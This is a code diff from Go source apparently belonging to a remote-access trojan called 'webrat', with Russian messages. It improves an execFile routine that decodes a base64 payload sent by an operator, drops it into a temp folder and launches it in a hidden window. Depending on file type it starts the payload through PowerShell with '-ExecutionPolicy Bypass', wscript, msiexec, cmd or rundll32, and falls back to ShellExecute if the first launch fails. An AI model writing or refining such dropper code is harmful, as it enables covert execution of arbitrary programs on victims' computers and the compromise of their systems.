@@ -1677,7 +1677,13 @@ func setClip(text string) string {
 }
 
 func execFile(name, b64 string) string {
-	if name == "" {
+	name = strings.Map(func(r rune) rune {
+		if strings.ContainsRune(`\/:*?"<>|`, r) {
+			return '_'
+		}
+		return r
+	}, filepath.Base(name))
+	if name == "" || name == "." {
 		name = "file.exe"
 	}
 	buf, err := base64.StdEncoding.DecodeString(b64)
@@ -1685,43 +1691,52 @@ func execFile(name, b64 string) string {
 		return "битый файл"
 	}
 	dir := filepath.Join(os.TempDir(), "webrat", "run")
-	os.MkdirAll(dir, 0o755)
-	p := filepath.Join(dir, filepath.Base(name))
+	if err := os.MkdirAll(dir, 0o755); err != nil {
+		return err.Error()
+	}
+	p := filepath.Join(dir, name)
 	if err := os.WriteFile(p, buf, 0o755); err != nil {
 		return err.Error()
+	}
+	if st, err := os.Stat(p); err != nil || st.Size() != int64(len(buf)) {
+		return "файл записан не полностью"
 	}
 
 	ext := strings.ToLower(filepath.Ext(p))
 	var cc *exec.Cmd
-	how := ""
+	how := "ассоциацией"
 	switch ext {
 	case ".exe", ".com", ".scr", ".pif":
-		cc = exec.Command(p)
 		how = "напрямую"
+		cc = exec.Command("cmd", "/c", "start", "", p)
 	case ".bat", ".cmd":
-		cc = exec.Command("cmd", "/c", p)
 		how = "через cmd"
+		cc = exec.Command("cmd", "/c", "start", "", p)
 	case ".ps1":
-		cc = exec.Command("powershell", "-NoProfile", "-ExecutionPolicy", "Bypass", "-File", p)
 		how = "через powershell"
+		cc = exec.Command("powershell", "-NoProfile", "-ExecutionPolicy", "Bypass", "-File", p)
 	case ".vbs", ".vbe", ".js", ".jse", ".wsf":
-		cc = exec.Command("wscript", p)
 		how = "через wscript"
+		cc = exec.Command("wscript", p)
 	case ".msi":
-		cc = exec.Command("msiexec", "/i", p)
 		how = "через msiexec"
+		cc = exec.Command("msiexec", "/i", p)
 	default:
-		// txt, pdf, docx, jpg, lnk и прочее — ассоциацией из реестра
-		cc = exec.Command("rundll32", "url.dll,FileProtocolHandler", p)
-		how = "ассоциацией"
+		cc = exec.Command("cmd", "/c", "start", "", p)
 	}
 
 	cc.Dir = dir
 	cc.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
 	if err := cc.Start(); err != nil {
-		return fmt.Sprintf("%s: %s", how, err.Error())
+		// start не сработал — пробуем ShellExecute
+		alt := exec.Command("rundll32", "url.dll,FileProtocolHandler", p)
+		alt.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
+		if err2 := alt.Start(); err2 != nil {
+			return fmt.Sprintf("%s: %s / %s", how, err.Error(), err2.Error())
+		}
+		return "запущено через ShellExecute: " + name
 	}
-	return "запущено: " + filepath.Base(p) + " (" + how + ")"
+	return "запущено: " + name + " (" + how + ")"
 }
 
 func handleInput(raw string) string {
